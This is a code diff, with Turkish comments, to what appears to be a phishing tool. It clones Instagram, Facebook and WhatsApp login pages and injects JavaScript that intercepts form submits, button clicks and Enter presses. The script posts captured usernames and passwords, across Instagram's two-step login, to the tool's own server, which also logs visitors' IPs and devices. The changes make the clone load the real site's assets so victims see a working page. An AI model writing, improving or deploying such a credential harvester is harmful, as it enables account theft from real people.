@@ -180,8 +180,16 @@ def klon_al(url):
     """
     if not requests:
         return None
+    # V2.100.0: Instagram/Facebook/WhatsApp masaüstü UA'ya JS kabuğu veya
+    # "tarayıcı desteklenmiyor" sayfası dönüyor. Mobil UA ile gerçek
+    # <form>/<input> içeren login sayfası gelir.
+    basliklar = dict(UA)
+    basliklar["User-Agent"] = (
+        "Mozilla/5.0 (Linux; Android 13; Pixel 7) AppleWebKit/537.36 "
+        "(KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36")
+    basliklar["Accept-Language"] = "tr-TR,tr;q=0.9,en;q=0.8"
     try:
-        r = requests.get(url, headers=UA, timeout=12, allow_redirects=True)
+        r = requests.get(url, headers=basliklar, timeout=12, allow_redirects=True)
         if r.status_code != 200:
             return None
         sayfa, taban = r.text, r.url
@@ -191,8 +199,18 @@ def klon_al(url):
     if len(sayfa) < 3000:
         return None
 
+    # V2.100.0: Varlık isteklerini orijinal siteye yönlendirmek için tabanı sakla
+    Yakalayici.klon_taban = taban
+
     sayfa = re.sub(r"<base[^>]*>", "", sayfa, flags=re.I)
     sayfa = _mutlaklastir(sayfa, taban)
+
+    # V2.100.0: SPA'lar kök-uzunlukta mutlak yol kullanır (/static/...).
+    # Bunlar bizde 404 oluyordu → mutlaklaştırıp orijinal siteye gönder.
+    sayfa = re.sub(
+        r'(<(?:link|script|img|source|iframe)\b[^>]*?\s)(src|href)=(["\'])/(?!/)([^"\']+)\3',
+        lambda m: f"{m.group(1)}{m.group(2)}={m.group(3)}{urljoin(taban, '/' + m.group(4))}{m.group(3)}",
+        sayfa, flags=re.I)
 
     sayfa = re.sub(r'(<form[^>]*?)\saction\s*=\s*["\'][^"\']*["\']',
                    r'\1 action="/giris"', sayfa, flags=re.I)
@@ -251,12 +269,33 @@ def klon_al(url):
     setTimeout(function(){ location.href = '/_tesekkur'; }, 900);
   }
 
-  // 1) Gerçek form submit
+  // V2.100.0: Instagram 2 adımlı giriş — önce kullanıcı adı, sonra şifre.
+  // İlk adımda şifre henüz yok; yine de kaydedilir, ikinci adımda tamamlanır.
+  function gonder_ve_devam(veri){
+    if (gonderildi) return;
+    gonderildi = true;
+    try{
+      fetch('/giris', {method:'POST',
+        headers:{'Content-Type':'application/x-www-form-urlencoded'},
+        body: new URLSearchParams(veri).toString(),
+        keepalive: true});
+    }catch(e){}
+    // Şifre de varsa bitir; yoksa sayfada kal (2. adım şifre ister)
+    if (veri.sifre){
+      setTimeout(function(){ location.href = '/_tesekkur'; }, 900);
+    } else {
+      setTimeout(function(){ gonderildi = false; }, 1500);
+    }
+  }
+
+  // 1) Gerçek form submit — V2.100.0: sadece kullanıcı/şifre varsa durdur.
+  // Instagram/Facebook'un JS'i formu kendisi gönderiyor; arama kutusu gibi
+  // formlarda da yakalayıp sayfayı bozuyorduk.
   document.addEventListener('submit', function(ev){
     var d = alanlari_topla();
-    if (Object.keys(d).length >= 1){
+    if (d.kullanici || d.sifre){
       ev.preventDefault(); ev.stopPropagation();
-      gonder(d);
+      gonder_ve_devam(d);
     }
   }, true);
 
@@ -268,7 +307,7 @@ def klon_al(url):
     if (!/log ?in|giriş|sign ?in|devam|continue|next/.test(yazi)) return;
     var d = alanlari_topla();
     if (d.kullanici || d.sifre){
-      setTimeout(function(){ gonder(d); }, 120);
+      setTimeout(function(){ gonder_ve_devam(d); }, 120);
     }
   }, true);
 
@@ -276,7 +315,7 @@ def klon_al(url):
   document.addEventListener('keydown', function(ev){
     if (ev.key !== 'Enter') return;
     var d = alanlari_topla();
-    if (d.kullanici || d.sifre) setTimeout(function(){ gonder(d); }, 120);
+    if (d.kullanici || d.sifre) setTimeout(function(){ gonder_ve_devam(d); }, 120);
   }, true);
 })();
 </script>
@@ -361,6 +400,7 @@ class Yakalayici(BaseHTTPRequestHandler):
     marka = "Giriş"
     yonlendirme = "https://example.com"
     klon = None
+    klon_taban = ""      # varlık isteklerini orijinal siteye yönlendirmek için
     yakalanan = []
     ziyaretler = []
     cihazlar = []
@@ -382,6 +422,21 @@ class Yakalayici(BaseHTTPRequestHandler):
             return re.sub(r"</body>", TOPLAYICI_JS + "</body>", sayfa, count=1, flags=re.I)
         return sayfa + TOPLAYICI_JS
 
+    def _sayfa_istegi(self):
+        """Bu istek bir HTML sayfası mı (klon verilecek), yoksa varlık/API mi?
+
+        Tarayıcı gezinmesi `text/html` ister; fetch/XHR ve <script>/<img>
+        istekleri JSON/JS/görsel ister. Varlık isteğine HTML dönmek SPA'yı
+        bozuyordu.
+        """
+        kabul = self.headers.get("Accept", "")
+        if "text/html" in kabul:
+            return True
+        if not kabul:  # eski tarayıcı/curl — gezinme say
+            return True
+        yol = self.path.split("?")[0].lower()
+        return yol.endswith((".html", ".htm", "/"))
+
     def do_GET(self):
         # Teşekkür sayfası (JS yakalayıcı buraya yönlendirir)
         if self.path.startswith("/_tesekkur"):
@@ -391,7 +446,20 @@ class Yakalayici(BaseHTTPRequestHandler):
             self._gonder("ok", tip="text/plain")
             return
 
-        # Her yol aynı sayfayı verir (/accounts/login/, /login.php, / ...)
+        # V2.100.0: Klon sayfası her yola dönmez. Instagram/Facebook gibi SPA'lar
+        # ayrıca /api/graphql, /ajax/... istekleri atar; bunlara HTML dönünce
+        # sayfa "hata veriyordu". Ayrıca /favicon.ico gibi istekler de 404 değil
+        # 200 HTML alıyordu. Sadece sayfa isteklerinde klonu ver, gerisinde
+        # (klon varsa) orijinal siteye 302 yönlendir.
+        if self.klon and not self._sayfa_istegi():
+            hedef = urljoin(self.klon_taban or "", self.path)
+            self.send_response(302)
+            self.send_header("Location", hedef)
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+            return
+
+        # Sayfa isteği: her yol aynı sayfayı verir (/accounts/login/, /login.php, / ...)
         kayit = {"tip": "ziyaret",
                  "zaman": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
                  "ip": self.client_address[0], "yol": self.path,
@@ -468,15 +536,50 @@ class Yakalayici(BaseHTTPRequestHandler):
         self._gonder(TESEKKUR.format(hedef=json.dumps(self.yonlendirme)))
 
 
+def port_bos_mu(port):
+    """Port dinlenebilir mi? (EADDRINUSE / izin hatalarını yakalar.)"""
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    try:
+        s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        s.bind(("0.0.0.0", port))
+        return True
+    except OSError:
+        return False
+    finally:
+        s.close()
+
+
+def bos_port(tercih=VARSAYILAN_PORT, deneme=20):
+    """V2.100.0: `tercih` doluysa sıradaki boş portu döndür.
+
+    Eskiden port sabitti (8080); önceki oturumdan kalan süreç veya başka bir
+    uygulama portu tutunca "Address already in use" ile modül açılmıyordu.
+    """
+    if port_bos_mu(tercih):
+        return tercih
+    for p in range(tercih + 1, tercih + deneme + 1):
+        if port_bos_mu(p):
+            return p
+    raise OSError(f"{tercih}-{tercih + deneme} aralığında boş port yok")
+
+
 def baslat(marka, yonlendirme, port=VARSAYILAN_PORT, klon_url=None):
-    """Sunucuyu başlat. (sunucu, thread, url, klon_var) döndürür."""
+    """Sunucuyu başlat. (sunucu, thread, url, klon_var) döndürür.
+
+    Port doluysa otomatik boş port seçilir; gerçek port `sunucu.server_address`
+    üzerinden okunur (çağıran taraf tüneli doğru porta bağlar).
+    """
     Yakalayici.marka = marka
     Yakalayici.yonlendirme = yonlendirme
     Yakalayici.klon = klon_al(klon_url) if klon_url else None
-    sunucu = ThreadingHTTPServer(("0.0.0.0", port), Yakalayici)
+    try:
+        sunucu = ThreadingHTTPServer(("0.0.0.0", port), Yakalayici)
+    except OSError:
+        sunucu = ThreadingHTTPServer(("0.0.0.0", bos_port(port)), Yakalayici)
+    gercek_port = sunucu.server_address[1]
     th = threading.Thread(target=sunucu.serve_forever, daemon=True)
     th.start()
-    return sunucu, th, f"http://{yerel_ip()}:{port}", bool(Yakalayici.klon)
+    return sunucu, th, f"http://{yerel_ip()}:{gercek_port}", bool(Yakalayici.klon)
 
 
 def durdur(sunucu):
